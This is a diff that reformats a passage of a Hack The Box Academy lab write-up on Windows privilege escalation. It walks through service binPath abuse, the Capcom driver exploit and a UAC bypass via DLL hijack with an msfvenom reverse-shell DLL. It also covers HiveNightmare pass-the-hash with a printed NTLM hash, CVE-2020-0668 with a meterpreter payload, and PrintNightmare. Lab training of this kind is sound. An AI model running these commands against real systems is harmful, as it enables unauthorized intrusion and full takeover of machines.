 ![Figure 28.1 — Lab execution and output verification (Page 28)](/assets/images/posts/htb-academy/windows-privilege-escalation/p028_01.png)
-*_Figure 28.1 — Lab execution and output verification (Page 28)_*
+*Figure 28.1 — Lab execution and output verification (Page 28)*
 
 ![Figure 28.2 — Lab execution and output verification (Page 28)](/assets/images/posts/htb-academy/windows-privilege-escalation/p028_02.jpg)
-*_Figure 28.2 — Lab execution and output verification (Page 28)_*
+*Figure 28.2 — Lab execution and output verification (Page 28)*
 
 ![Figure 28.3 — Lab execution and output verification (Page 28)](/assets/images/posts/htb-academy/windows-privilege-escalation/p028_03.jpg)
-*_Figure 28.3 — Lab execution and output verification (Page 28)_*
+*Figure 28.3 — Lab execution and output verification (Page 28)*
 
 
 #### Technical Methodology & Exploit Execution:
 
+```powershell
 sc.exe sdshow DNS
+```
 
 
 The keyword is 'RPWP' which means we have RP=service start permissions, and
 WP=service stop permissions. For further reading.
 
-Good – we can restart the service, lets restart it:
+Good – we can restart the service, let's restart it:
+
+```powershell
 cmd /c 'sc stop dns'
 cmd /c 'sc start dns'
+```
 
 
 Now  let's confirm our user was added to 'domain admins' group:
@@ -811,26 +878,23 @@ net group "Domain Admins" /dom
 ```
 
 ![Figure 29.1 — Lab execution and output verification (Page 29)](/assets/images/posts/htb-academy/windows-privilege-escalation/p029_01.jpg)
-*_Figure 29.1 — Lab execution and output verification (Page 29)_*
+*Figure 29.1 — Lab execution and output verification (Page 29)*
 
 ![Figure 29.2 — Lab execution and output verification (Page 29)](/assets/images/posts/htb-academy/windows-privilege-escalation/p029_02.jpg)
-*_Figure 29.2 — Lab execution and output verification (Page 29)_*
+*Figure 29.2 — Lab execution and output verification (Page 29)*
 
 
 #### Technical Methodology & Exploit Execution:
 
 shutdown /l
-the command will kick us off from the RDP ,
-```bash
-run the 'xfreerdp' command again and login.
-```
+the command will kick us off from the RDP , run the 'xfreerdp' command again and login.
 When done – we will have access to the flag within admin folder:
 
 ![Figure 30.1 — Lab execution and output verification (Page 30)](/assets/images/posts/htb-academy/windows-privilege-escalation/p030_01.png)
-*_Figure 30.1 — Lab execution and output verification (Page 30)_*
+*Figure 30.1 — Lab execution and output verification (Page 30)*
 
 ![Figure 30.2 — Lab execution and output verification (Page 30)](/assets/images/posts/htb-academy/windows-privilege-escalation/p030_02.png)
-*_Figure 30.2 — Lab execution and output verification (Page 30)_*
+*Figure 30.2 — Lab execution and output verification (Page 30)*
 
 
 ### Print Operators
@@ -843,7 +907,7 @@ When done – we will have access to the flag within admin folder:
 #### Technical Methodology & Exploit Execution:
 
 First, we RDP login to the windows target machine.
-Then, on ADMINISTRATOR powershell - lets run:
+Then, on ADMINISTRATOR powershell - let's run:
 ```bash
 whoami /priv
 ```
@@ -857,25 +921,29 @@ Let's cd our way to tools, and see what we have:
 ```bash
 cd C:\Tools
 ```
+
+```bash
 ls
+```
+
 we have several tools available for us in the target machine.
 
 ![Figure 31.1 — Lab execution and output verification (Page 31)](/assets/images/posts/htb-academy/windows-privilege-escalation/p031_01.png)
-*_Figure 31.1 — Lab execution and output verification (Page 31)_*
+*Figure 31.1 — Lab execution and output verification (Page 31)*
 
 ![Figure 31.2 — Lab execution and output verification (Page 31)](/assets/images/posts/htb-academy/windows-privilege-escalation/p031_02.jpg)
-*_Figure 31.2 — Lab execution and output verification (Page 31)_*
+*Figure 31.2 — Lab execution and output verification (Page 31)*
 
 
 We can see we have in out disposal 'EnableSeLoadDriverPrivilege' executable
-tool, lets run it:
+tool, let's run it:
 .\EnableSeLoadDriverPrivilege.exe
 
 
 We see our necessary privilege had enabled.
 Now, we will run ExploitCapcom:
 .\ExploitCapcom\ExploitCapcom.exe
-When running -  A system cmd-shell will spawned, lets run whoami in it:
+When running -  A system cmd-shell will spawned, let's run whoami in it:
 ```bash
 whoami
 ```
@@ -883,11 +951,15 @@ whoami
 
 We are system.
 Let's run:
+
+```powershell
 type C:\Users\Administrator\Desktop\flag.txt > output.txt
+```
+
 *The output redirection is essential because in the system-cmd terminal you
 can't mark text for copy. *
 The execution will create a file called 'output.txt' on where we run it (in this
-case its 'C:\Tools') – that file will contain the command output – the flag, lets
+case its 'C:\Tools') – that file will contain the command output – the flag, let's
 open the file:
 
 *NOTE – the section mentioned an additional step of adding a reference to the
@@ -896,13 +968,13 @@ completion therefore it was not included. For further info – go to the section
 guide in the link at the begging of the writeup. *
 
 ![Figure 32.1 — Lab execution and output verification (Page 32)](/assets/images/posts/htb-academy/windows-privilege-escalation/p032_01.png)
-*_Figure 32.1 — Lab execution and output verification (Page 32)_*
+*Figure 32.1 — Lab execution and output verification (Page 32)*
 
 ![Figure 32.2 — Lab execution and output verification (Page 32)](/assets/images/posts/htb-academy/windows-privilege-escalation/p032_02.png)
-*_Figure 32.2 — Lab execution and output verification (Page 32)_*
+*Figure 32.2 — Lab execution and output verification (Page 32)*
 
 ![Figure 32.3 — Lab execution and output verification (Page 32)](/assets/images/posts/htb-academy/windows-privilege-escalation/p032_03.png)
-*_Figure 32.3 — Lab execution and output verification (Page 32)_*
+*Figure 32.3 — Lab execution and output verification (Page 32)*
 
 
 ### Server Operators
@@ -915,7 +987,7 @@ guide in the link at the begging of the writeup. *
 #### Technical Methodology & Exploit Execution:
 
 First, we RDP login to the windows target machine.
-Then – lets check our group with the cmd (also powershell can be used,but this
+Then – let's check our group with the cmd (also powershell can be used,but this
 time we will use cmd):
 ```bash
 whoami /groups
@@ -924,16 +996,20 @@ The group relevant for us in this case is 'Server Operators'
 
 
 Then, we run the cmd command:
+
+```powershell
 sc qc AppReadiness
+```
+
 to query the 'app-readiness' service for information:
 
 The service starts as SYSTEM.
 
 ![Figure 33.1 — Lab execution and output verification (Page 33)](/assets/images/posts/htb-academy/windows-privilege-escalation/p033_01.jpg)
-*_Figure 33.1 — Lab execution and output verification (Page 33)_*
+*Figure 33.1 — Lab execution and output verification (Page 33)*
 
 ![Figure 33.2 — Lab execution and output verification (Page 33)](/assets/images/posts/htb-academy/windows-privilege-escalation/p033_02.jpg)
-*_Figure 33.2 — Lab execution and output verification (Page 33)_*
+*Figure 33.2 — Lab execution and output verification (Page 33)*
 
 
 #### Technical Methodology & Exploit Execution:
@@ -943,16 +1019,18 @@ net localgroup Administrators
 ```
 
 ![Figure 34.1 — Lab execution and output verification (Page 34)](/assets/images/posts/htb-academy/windows-privilege-escalation/p034_01.jpg)
-*_Figure 34.1 — Lab execution and output verification (Page 34)_*
+*Figure 34.1 — Lab execution and output verification (Page 34)*
 
 ![Figure 34.2 — Lab execution and output verification (Page 34)](/assets/images/posts/htb-academy/windows-privilege-escalation/p034_02.jpg)
-*_Figure 34.2 — Lab execution and output verification (Page 34)_*
+*Figure 34.2 — Lab execution and output verification (Page 34)*
 
 
 #### Technical Methodology & Exploit Execution:
 
-sc config AppReadiness binPath= "cmd /c net localgroup
-Administrators server_adm /add"
+```powershell
+sc config AppReadiness binPath= "cmd /c net localgroup Administrators server_adm /add"
+```
+
 'server_adm' is our username. The command is expected to take a path to
 executable, but here it takes the cmd command 'net localgroup Administrators
 server_adm /add' on the executable path to run.
@@ -962,23 +1040,23 @@ So in our case the service is taking our user-adding to Administrarors group
 cmd command instead of path to executable:
 
 
-Now lets start the service:
+Now let's start the service:
 
 Now – the service start up had failed (because its input is not a path), BUT - our
-cmd command was executed, to confirm - lets check
+cmd command was executed, to confirm - let's check
 ```bash
 net localgroup Administrators
 ```
 again:
 
 ![Figure 35.1 — Lab execution and output verification (Page 35)](/assets/images/posts/htb-academy/windows-privilege-escalation/p035_01.jpg)
-*_Figure 35.1 — Lab execution and output verification (Page 35)_*
+*Figure 35.1 — Lab execution and output verification (Page 35)*
 
 ![Figure 35.2 — Lab execution and output verification (Page 35)](/assets/images/posts/htb-academy/windows-privilege-escalation/p035_02.jpg)
-*_Figure 35.2 — Lab execution and output verification (Page 35)_*
+*Figure 35.2 — Lab execution and output verification (Page 35)*
 
 ![Figure 35.3 — Lab execution and output verification (Page 35)](/assets/images/posts/htb-academy/windows-privilege-escalation/p035_03.jpg)
-*_Figure 35.3 — Lab execution and output verification (Page 35)_*
+*Figure 35.3 — Lab execution and output verification (Page 35)*
 
 
 #### Technical Methodology & Exploit Execution:
@@ -988,10 +1066,10 @@ and RDP login again – when re-logged in, the administrative privileges of our
 user will take place, and we can get our way to the flag:
 
 ![Figure 36.1 — Lab execution and output verification (Page 36)](/assets/images/posts/htb-academy/windows-privilege-escalation/p036_01.jpg)
-*_Figure 36.1 — Lab execution and output verification (Page 36)_*
+*Figure 36.1 — Lab execution and output verification (Page 36)*
 
 ![Figure 36.2 — Lab execution and output verification (Page 36)](/assets/images/posts/htb-academy/windows-privilege-escalation/p036_02.jpg)
-*_Figure 36.2 — Lab execution and output verification (Page 36)_*
+*Figure 36.2 — Lab execution and output verification (Page 36)*
 
 
 ### User Account Control
@@ -1010,23 +1088,26 @@ There are several approaches it can be done, we will use the approach depicted
 by the section.
 We will begin in the linux attacker pwnbox – we will use 'msfvenom' to create a
 malicious dll with the command:
-msfvenom -p windows/shell_reverse_tcp LHOST=10.10.15.241
-LPORT=4444 -f dll > srrstr.dll
+
+```bash
+msfvenom -p windows/shell_reverse_tcp LHOST=10.10.15.241 LPORT=4444 -f dll > srrstr.dll
+```
+
 *the payload will initiate reverse shell to attacker in the IP '10.10.15.241' and
 port 4444. *
 When done, we will confirm payload creation with 'ls':
 
-Now lets transfer the created payload to the target machine, via python temp
-server  - lets initialize on the pwnbox the server:
+Now let's transfer the created payload to the target machine, via python temp
+server  - let's initialize on the pwnbox the server:
 ```bash
 python -m http.server 8080
 ```
 
 ![Figure 37.1 — Lab execution and output verification (Page 37)](/assets/images/posts/htb-academy/windows-privilege-escalation/p037_01.jpg)
-*_Figure 37.1 — Lab execution and output verification (Page 37)_*
+*Figure 37.1 — Lab execution and output verification (Page 37)*
 
 ![Figure 37.2 — Lab execution and output verification (Page 37)](/assets/images/posts/htb-academy/windows-privilege-escalation/p037_02.jpg)
-*_Figure 37.2 — Lab execution and output verification (Page 37)_*
+*Figure 37.2 — Lab execution and output verification (Page 37)*
 
 
 and on the target machine – on the path 'C:\Users\sarah\Documents' ('sarah'
@@ -1037,7 +1118,7 @@ iwr -uri http://10.10.15.241:8080/srrstr.dll -outfile
 srrstr.dll
 
 
-Now that the malicious payload dll is on the target machine, lets explain a bit
+Now that the malicious payload dll is on the target machine, let's explain a bit
 how it is executed to initiate a reverse shell, first – running:
 [environment]::OSVersion.Version
 Will give us the machine OS version:
@@ -1051,7 +1132,10 @@ without the need for a UAC consent prompt. The
 serves our malicious reverse shell payload.
 The 'SystemPropertiesAdvanced.exe' will look for the dll, among other places,
 in any path found within
+
+```powershell
 cmd /c echo %PATH%
+```
 
 
 We will select the last path:
@@ -1059,27 +1143,29 @@ We will select the last path:
 And copy our malicious dll file there
 
 ![Figure 38.1 — Lab execution and output verification (Page 38)](/assets/images/posts/htb-academy/windows-privilege-escalation/p038_01.jpg)
-*_Figure 38.1 — Lab execution and output verification (Page 38)_*
+*Figure 38.1 — Lab execution and output verification (Page 38)*
 
 ![Figure 38.2 — Lab execution and output verification (Page 38)](/assets/images/posts/htb-academy/windows-privilege-escalation/p038_02.png)
-*_Figure 38.2 — Lab execution and output verification (Page 38)_*
+*Figure 38.2 — Lab execution and output verification (Page 38)*
 
 ![Figure 38.3 — Lab execution and output verification (Page 38)](/assets/images/posts/htb-academy/windows-privilege-escalation/p038_03.jpg)
-*_Figure 38.3 — Lab execution and output verification (Page 38)_*
+*Figure 38.3 — Lab execution and output verification (Page 38)*
 
 
-cp C:\Users\sarah\Documents\srrstr.dll
-C:\Users\sarah\AppData\Local\Microsoft\WindowsApps\srrstr.dl
+```bash
+cp C:\Users\sarah\Documents\srrstr.dll C:\Users\sarah\AppData\Local\Microsoft\WindowsApps\srrstr.dl
+```
+
 l
 
 
-We are ready to execute the dll, first lets open a netcat listener on the pwnbox:
+We are ready to execute the dll, first let's open a netcat listener on the pwnbox:
 ```bash
 nc -lnvp 4444
 ```
 
 
-When the listener is active, lets execute the executable
+When the listener is active, let's execute the executable
 'SystemPropertiesAdvanced.exe' with the command
 C:\Windows\SysWOW64\SystemPropertiesAdvanced.exe
 'SystemPropertiesAdvanced.exe' is 32bit auto elevating binary, which executing
@@ -1091,22 +1177,25 @@ But on the pwnbox:
 We have a shell!
 All we have to do is to get the flag from the reverse shell (which is a cmd so its
 color is black):
+
+```powershell
 type C:\Users\sarah\Desktop\flag.txt
+```
 
 ![Figure 39.1 — Lab execution and output verification (Page 39)](/assets/images/posts/htb-academy/windows-privilege-escalation/p039_01.jpg)
-*_Figure 39.1 — Lab execution and output verification (Page 39)_*
+*Figure 39.1 — Lab execution and output verification (Page 39)*
 
 ![Figure 39.2 — Lab execution and output verification (Page 39)](/assets/images/posts/htb-academy/windows-privilege-escalation/p039_02.jpg)
-*_Figure 39.2 — Lab execution and output verification (Page 39)_*
+*Figure 39.2 — Lab execution and output verification (Page 39)*
 
 ![Figure 39.3 — Lab execution and output verification (Page 39)](/assets/images/posts/htb-academy/windows-privilege-escalation/p039_03.jpg)
-*_Figure 39.3 — Lab execution and output verification (Page 39)_*
+*Figure 39.3 — Lab execution and output verification (Page 39)*
 
 ![Figure 39.4 — Lab execution and output verification (Page 39)](/assets/images/posts/htb-academy/windows-privilege-escalation/p039_04.jpg)
-*_Figure 39.4 — Lab execution and output verification (Page 39)_*
+*Figure 39.4 — Lab execution and output verification (Page 39)*
 
 ![Figure 39.5 — Lab execution and output verification (Page 39)](/assets/images/posts/htb-academy/windows-privilege-escalation/p039_05.jpg)
-*_Figure 39.5 — Lab execution and output verification (Page 39)_*
+*Figure 39.5 — Lab execution and output verification (Page 39)*
 
 
 ### Weak Permissions
@@ -1134,56 +1223,67 @@ that triggers the audit functionality.
 Here are some of its functions:
 
 
-Now lets see the command's output in the target machine:
+Now let's see the command's output in the target machine:
 
 ![Figure 40.1 — Lab execution and output verification (Page 40)](/assets/images/posts/htb-academy/windows-privilege-escalation/p040_01.png)
-*_Figure 40.1 — Lab execution and output verification (Page 40)_*
+*Figure 40.1 — Lab execution and output verification (Page 40)*
 
 
 #### Technical Methodology & Exploit Execution:
 
-icacls "C:\Program Files
-(x86)\PCProtect\SecurityService.exe"
+```powershell
+icacls "C:\Program Files (x86)\PCProtect\SecurityService.exe"
+```
+
 using the 'icacls' tool to check the the 'ACL' (Access Control List) of the service
 
 Everyone has full access rights for the binary, including writing access.
 
-Now – lets confirm that the service runs on system privileges, we will use the
+Now – let's confirm that the service runs on system privileges, we will use the
 command:
+
+```powershell
 cmd /c "sc qc SecurityService"
+```
+
 the service runs with SYSTEM privileges:
 
 ![Figure 41.1 — Lab execution and output verification (Page 41)](/assets/images/posts/htb-academy/windows-privilege-escalation/p041_01.jpg)
-*_Figure 41.1 — Lab execution and output verification (Page 41)_*
+*Figure 41.1 — Lab execution and output verification (Page 41)*
 
 ![Figure 41.2 — Lab execution and output verification (Page 41)](/assets/images/posts/htb-academy/windows-privilege-escalation/p041_02.jpg)
-*_Figure 41.2 — Lab execution and output verification (Page 41)_*
+*Figure 41.2 — Lab execution and output verification (Page 41)*
 
 ![Figure 41.3 — Lab execution and output verification (Page 41)](/assets/images/posts/htb-academy/windows-privilege-escalation/p041_03.jpg)
-*_Figure 41.3 — Lab execution and output verification (Page 41)_*
+*Figure 41.3 — Lab execution and output verification (Page 41)*
 
 
 ![Figure 42.1 — Lab execution and output verification (Page 42)](/assets/images/posts/htb-academy/windows-privilege-escalation/p042_01.jpg)
-*_Figure 42.1 — Lab execution and output verification (Page 42)_*
+*Figure 42.1 — Lab execution and output verification (Page 42)*
 
 ![Figure 42.2 — Lab execution and output verification (Page 42)](/assets/images/posts/htb-academy/windows-privilege-escalation/p042_02.jpg)
-*_Figure 42.2 — Lab execution and output verification (Page 42)_*
+*Figure 42.2 — Lab execution and output verification (Page 42)*
 
 ![Figure 42.3 — Lab execution and output verification (Page 42)](/assets/images/posts/htb-academy/windows-privilege-escalation/p042_03.jpg)
-*_Figure 42.3 — Lab execution and output verification (Page 42)_*
+*Figure 42.3 — Lab execution and output verification (Page 42)*
 
 
 #### Technical Methodology & Exploit Execution:
 
+```powershell
 cmd /c "sc start SecurityService"
+```
 
 
-the command's output may say failed, but on the listener we have shell, lets
+the command's output may say failed, but on the listener we have shell, let's
 see we have system privilege shell with 'whoami':
 
 We are system!
-Lets get the flag:
+Let's get the flag:
+
+```powershell
 type C:\Users\sarah\Desktop\ WeakPerms\flag.txt
+```
 
 
 Method 2:
@@ -1192,20 +1292,20 @@ When we first run:
 We have also detected the Modifiable service 'WindscribeService'.
 
 ![Figure 43.1 — Lab execution and output verification (Page 43)](/assets/images/posts/htb-academy/windows-privilege-escalation/p043_01.jpg)
-*_Figure 43.1 — Lab execution and output verification (Page 43)_*
+*Figure 43.1 — Lab execution and output verification (Page 43)*
 
 ![Figure 43.2 — Lab execution and output verification (Page 43)](/assets/images/posts/htb-academy/windows-privilege-escalation/p043_02.jpg)
-*_Figure 43.2 — Lab execution and output verification (Page 43)_*
+*Figure 43.2 — Lab execution and output verification (Page 43)*
 
 ![Figure 43.3 — Lab execution and output verification (Page 43)](/assets/images/posts/htb-academy/windows-privilege-escalation/p043_03.jpg)
-*_Figure 43.3 — Lab execution and output verification (Page 43)_*
+*Figure 43.3 — Lab execution and output verification (Page 43)*
 
 
-Lets open cmd on 'C:\Tools' and check its accesses with 'accesschk.exe':
+Let's open cmd on 'C:\Tools' and check its accesses with 'accesschk.exe':
 accesschk.exe /accepteula -quvcw WindscribeService
 with the flag info of:
 
-And lets see the output:
+And let's see the output:
 
 All Authenticated users have 'SERVICE_ALL_ACCESS' on the service, meaning
 anyone can do anything on it.
@@ -1220,28 +1320,32 @@ to check what users belong to 'administrators' group, and confirm out user
 Our 'htb-student' is not here.
 
 ![Figure 44.1 — Lab execution and output verification (Page 44)](/assets/images/posts/htb-academy/windows-privilege-escalation/p044_01.png)
-*_Figure 44.1 — Lab execution and output verification (Page 44)_*
+*Figure 44.1 — Lab execution and output verification (Page 44)*
 
 ![Figure 44.2 — Lab execution and output verification (Page 44)](/assets/images/posts/htb-academy/windows-privilege-escalation/p044_02.jpg)
-*_Figure 44.2 — Lab execution and output verification (Page 44)_*
+*Figure 44.2 — Lab execution and output verification (Page 44)*
 
 ![Figure 44.3 — Lab execution and output verification (Page 44)](/assets/images/posts/htb-academy/windows-privilege-escalation/p044_03.jpg)
-*_Figure 44.3 — Lab execution and output verification (Page 44)_*
+*Figure 44.3 — Lab execution and output verification (Page 44)*
 
 
 #### Technical Methodology & Exploit Execution:
 
-sc config WindscribeService binpath="cmd /c net localgroup
-administrators htb-student /add"
+```powershell
+sc config WindscribeService binpath="cmd /c net localgroup administrators htb-student /add"
+```
 
 
 then we restart the service:
+
+```powershell
 sc stop WindscribeService
 sc start WindscribeService
+```
 
 
 the service starting had failed because the provided input path was obviously
-invalid during configuration, but the command has been executed, lets confirm
+invalid during configuration, but the command has been executed, let's confirm
 'htb-student' addition to administrators:
 ```bash
 net localgroup administrators
@@ -1252,16 +1356,16 @@ then we logout ('shutdown /l') and in again (using RDP), and we can take the
 flag from the Administrator's Desktop\WeakPerms:
 
 ![Figure 45.1 — Lab execution and output verification (Page 45)](/assets/images/posts/htb-academy/windows-privilege-escalation/p045_01.jpg)
-*_Figure 45.1 — Lab execution and output verification (Page 45)_*
+*Figure 45.1 — Lab execution and output verification (Page 45)*
 
 ![Figure 45.2 — Lab execution and output verification (Page 45)](/assets/images/posts/htb-academy/windows-privilege-escalation/p045_02.jpg)
-*_Figure 45.2 — Lab execution and output verification (Page 45)_*
+*Figure 45.2 — Lab execution and output verification (Page 45)*
 
 ![Figure 45.3 — Lab execution and output verification (Page 45)](/assets/images/posts/htb-academy/windows-privilege-escalation/p045_03.jpg)
-*_Figure 45.3 — Lab execution and output verification (Page 45)_*
+*Figure 45.3 — Lab execution and output verification (Page 45)*
 
 ![Figure 45.4 — Lab execution and output verification (Page 45)](/assets/images/posts/htb-academy/windows-privilege-escalation/p045_04.jpg)
-*_Figure 45.4 — Lab execution and output verification (Page 45)_*
+*Figure 45.4 — Lab execution and output verification (Page 45)*
 
 
 ### Kernel Exploits
@@ -1279,7 +1383,7 @@ Method 1: we will use this CVE-2021-36934 HiveNightmare exploit that allows
 any user to access the registry data regardless of privilege (normally
 administrative privilege are required to access the registry in windows)
 We have the tool already built in, within the target machine, in path 'C:\Tools'.
-Its called 'CVE-2021-36934.exe', lets use it:
+Its called 'CVE-2021-36934.exe', let's use it:
 .\ CVE-2021-36934.exe
 
 
@@ -1288,27 +1392,30 @@ Administrator NTLM hash.
 Can we use it to smb login to the machine via 'pass the hash' technique and get
 the flag:
 On the pwnbox, run the command:
-smbclient.py INLANEFREIGHT/administrator@`<target-IP>` -hashes
+
+```bash
+smbclient.py INLANEFREIGHT/administrator@<target-IP> -hashes
+```
+
 :7796ee39fd3a9c3a1844556115ae1a54
 using smbclient tool to smb connect to the target machine, using the
 Administrator's NTLM hash captured with the 'HiveKnightmare'.
 
 ![Figure 46.1 — Lab execution and output verification (Page 46)](/assets/images/posts/htb-academy/windows-privilege-escalation/p046_01.jpg)
-*_Figure 46.1 — Lab execution and output verification (Page 46)_*
+*Figure 46.1 — Lab execution and output verification (Page 46)*
 
 
-We will be presented with smb CLI (in sucsessfull login):
+We will be presented with smb CLI (in successful login):
 in it we will enter the commands:
 shares
 ```bash
-use C$
+use C$ get Users\Administrator\Desktop\flag.txt
 ```
-get Users\Administrator\Desktop\flag.txt
 
 
 The the commands are executed, we will have the flag in our user's home
 directory on pwnbox (the 'get' commands performs the download'),
-Lets cat it:
+Let's cat it:
 
 
 Method 2: we will use CVE-2020-0668 - A Trivial Privilege Escalation Bug in
@@ -1319,31 +1426,31 @@ We will have the CVE-2020-0668 directory already built in, in 'C:\Tools'
 We will use the exploit to write to the service 'maintenanceservice'.
 
 ![Figure 47.1 — Lab execution and output verification (Page 47)](/assets/images/posts/htb-academy/windows-privilege-escalation/p047_01.jpg)
-*_Figure 47.1 — Lab execution and output verification (Page 47)_*
+*Figure 47.1 — Lab execution and output verification (Page 47)*
 
 ![Figure 47.2 — Lab execution and output verification (Page 47)](/assets/images/posts/htb-academy/windows-privilege-escalation/p047_02.jpg)
-*_Figure 47.2 — Lab execution and output verification (Page 47)_*
+*Figure 47.2 — Lab execution and output verification (Page 47)*
 
 ![Figure 47.3 — Lab execution and output verification (Page 47)](/assets/images/posts/htb-academy/windows-privilege-escalation/p047_03.jpg)
-*_Figure 47.3 — Lab execution and output verification (Page 47)_*
+*Figure 47.3 — Lab execution and output verification (Page 47)*
 
 ![Figure 47.4 — Lab execution and output verification (Page 47)](/assets/images/posts/htb-academy/windows-privilege-escalation/p047_04.jpg)
-*_Figure 47.4 — Lab execution and output verification (Page 47)_*
+*Figure 47.4 — Lab execution and output verification (Page 47)*
 
 
 #### Technical Methodology & Exploit Execution:
 
-msfvenom -p windows/x64/meterpreter/reverse_https
-LHOST=`<attacker-IP>` LPORT=4444 -f exe >
-maintenanceservice.exe
+```bash
+msfvenom -p windows/x64/meterpreter/reverse_https LHOST=<attacker-IP> LPORT=4444 -f exe > maintenanceservice.exe
+```
 *port value is already built-in for '4444'. *
 When done, we will confirm generation with 'ls' command:
 
 ![Figure 48.1 — Lab execution and output verification (Page 48)](/assets/images/posts/htb-academy/windows-privilege-escalation/p048_01.jpg)
-*_Figure 48.1 — Lab execution and output verification (Page 48)_*
+*Figure 48.1 — Lab execution and output verification (Page 48)*
 
 ![Figure 48.2 — Lab execution and output verification (Page 48)](/assets/images/posts/htb-academy/windows-privilege-escalation/p048_02.jpg)
-*_Figure 48.2 — Lab execution and output verification (Page 48)_*
+*Figure 48.2 — Lab execution and output verification (Page 48)*
 
 
 Now we have to transfer the file from attacker pwnbox to target windows (to
@@ -1355,13 +1462,11 @@ python -m http.server 8080
 We will download 2 copies of the file (section instructions, and I tried the
 method without it (one copy for both purposes – didn't work)):
 ```bash
-iwr -uri http://10.10.15.241:8080/maintenanceservice.exe -
-outfile maintenanceservice.exe
+iwr -uri http://10.10.15.241:8080/maintenanceservice.exe -outfile maintenanceservice.exe
 ```
 
 ```bash
-iwr -uri http://10.10.15.241:8080/maintenanceservice.exe -
-outfile maintenanceservice2.exe
+iwr -uri http://10.10.15.241:8080/maintenanceservice.exe -outfile maintenanceservice2.exe
 ```
 
 at the end of the transfer, we ls on the windows target machine to confirm exe
@@ -1373,10 +1478,10 @@ machine, we will set metasploit listener on pwnbox in advance with the
 settings:
 
 ![Figure 49.1 — Lab execution and output verification (Page 49)](/assets/images/posts/htb-academy/windows-privilege-escalation/p049_01.jpg)
-*_Figure 49.1 — Lab execution and output verification (Page 49)_*
+*Figure 49.1 — Lab execution and output verification (Page 49)*
 
 ![Figure 49.2 — Lab execution and output verification (Page 49)](/assets/images/posts/htb-academy/windows-privilege-escalation/p049_02.jpg)
-*_Figure 49.2 — Lab execution and output verification (Page 49)_*
+*Figure 49.2 — Lab execution and output verification (Page 49)*
 
 
 #### Technical Methodology & Exploit Execution:
@@ -1386,9 +1491,11 @@ student\Desktop\maintenanceservice.exe "C:\Program Files
 (x86)\Mozilla Maintenance Service\maintenanceservice.exe"
 
 
-Lets check our permissions now with:
-icacls "c:\Program Files (x86)\Mozilla Maintenance
-Service\maintenanceservice.exe"
+Let's check our permissions now with:
+
+```powershell
+icacls "c:\Program Files (x86)\Mozilla Maintenance Service\maintenanceservice.exe"
+```
 
 
 Now our user 'htb-student' has full permissions ('F') over the executable, that
@@ -1405,19 +1512,24 @@ first copy)
 We will use the command:
 
 ![Figure 50.1 — Lab execution and output verification (Page 50)](/assets/images/posts/htb-academy/windows-privilege-escalation/p050_01.jpg)
-*_Figure 50.1 — Lab execution and output verification (Page 50)_*
+*Figure 50.1 — Lab execution and output verification (Page 50)*
 
 ![Figure 50.2 — Lab execution and output verification (Page 50)](/assets/images/posts/htb-academy/windows-privilege-escalation/p050_02.jpg)
-*_Figure 50.2 — Lab execution and output verification (Page 50)_*
+*Figure 50.2 — Lab execution and output verification (Page 50)*
 
 
-cp C:\Users\htb-student\Desktop\maintenanceservice2.exe
-"c:\Program Files (x86)\Mozilla Maintenance
-Service\maintenanceservice.exe"
+```bash
+cp C:\Users\htb-student\Desktop\maintenanceservice2.exe "c:\Program Files (x86)\Mozilla Maintenance Service\maintenanceservice.exe"
+```
+
 to copy the malicious exe to the original one, overwrite it.
 
 Then we are ready to initiate the reverse shell, we will run
+
+```powershell
 cmd /c 'net start MozillaMaintenance'
+```
+
 and on the pwnbox listener, we will have a reverse shell:
 
 
@@ -1430,10 +1542,10 @@ after few seconds and its impossible to get the flag directly from it (the shell
 will not recognize the path). *
 
 ![Figure 51.1 — Lab execution and output verification (Page 51)](/assets/images/posts/htb-academy/windows-privilege-escalation/p051_01.jpg)
-*_Figure 51.1 — Lab execution and output verification (Page 51)_*
+*Figure 51.1 — Lab execution and output verification (Page 51)*
 
 ![Figure 51.2 — Lab execution and output verification (Page 51)](/assets/images/posts/htb-academy/windows-privilege-escalation/p051_02.jpg)
-*_Figure 51.2 — Lab execution and output verification (Page 51)_*
+*Figure 51.2 — Lab execution and output verification (Page 51)*
 
 
 #### Technical Methodology & Exploit Execution:
@@ -1446,31 +1558,34 @@ checks its existence (if it doesn't exists, we will get 'path does not exists' e
 
 Ok it exists
 Now we can use the command:
+
+```powershell
 Set-ExecutionPolicy Bypass -Scope Process
+```
+
 To bypass execution policy (select 'A' – Yes to All):
 
 
 Now we can run the exploit (reminder – the tool is provided for us in 'c:\Tools'),
 with the commands:
-```bash
+```powershell
 Import-Module .\CVE-2021-1675.ps1
+Invoke-Nightmare -NewUser "jonsnow" -NewPassword "yigrette" -DriverName "PrintIt"
 ```
-Invoke-Nightmare -NewUser "jonsnow" -NewPassword "yigrette"
--DriverName "PrintIt"
 To use the exploit to generate a new user 'jonsnow' with administrative
 privilege (and belongs to the administrators group):
 
 ![Figure 52.1 — Lab execution and output verification (Page 52)](/assets/images/posts/htb-academy/windows-privilege-escalation/p052_01.jpg)
-*_Figure 52.1 — Lab execution and output verification (Page 52)_*
+*Figure 52.1 — Lab execution and output verification (Page 52)*
 
 ![Figure 52.2 — Lab execution and output verification (Page 52)](/assets/images/posts/htb-academy/windows-privilege-escalation/p052_02.jpg)
-*_Figure 52.2 — Lab execution and output verification (Page 52)_*
+*Figure 52.2 — Lab execution and output verification (Page 52)*
 
 ![Figure 52.3 — Lab execution and output verification (Page 52)](/assets/images/posts/htb-academy/windows-privilege-escalation/p052_03.jpg)
-*_Figure 52.3 — Lab execution and output verification (Page 52)_*
+*Figure 52.3 — Lab execution and output verification (Page 52)*
 
 
-Lets confirm the user 'jonsnow' was indeed added, and belongs to
+Let's confirm the user 'jonsnow' was indeed added, and belongs to
 administrators:
 ```bash
 net user jonsnow
@@ -1485,19 +1600,19 @@ net localgroup administrators
 for absolute certainty:
 
 *
-Ok, lets logout from the user ('shutdown /l'), and rdp using jonsnow credentials
+Ok, let's logout from the user ('shutdown /l'), and rdp using jonsnow credentials
 ```bash
 xfreerdp /v:<Target-IP> /u:jonsnow /p:yigrette /dynamic-resolution
 ```
 
 ![Figure 53.1 — Lab execution and output verification (Page 53)](/assets/images/posts/htb-academy/windows-privilege-escalation/p053_01.jpg)
-*_Figure 53.1 — Lab execution and output verification (Page 53)_*
+*Figure 53.1 — Lab execution and output verification (Page 53)*
 
 ![Figure 53.2 — Lab execution and output verification (Page 53)](/assets/images/posts/htb-academy/windows-privilege-escalation/p053_02.jpg)
-*_Figure 53.2 — Lab execution and output verification (Page 53)_*
+*Figure 53.2 — Lab execution and output verification (Page 53)*
 
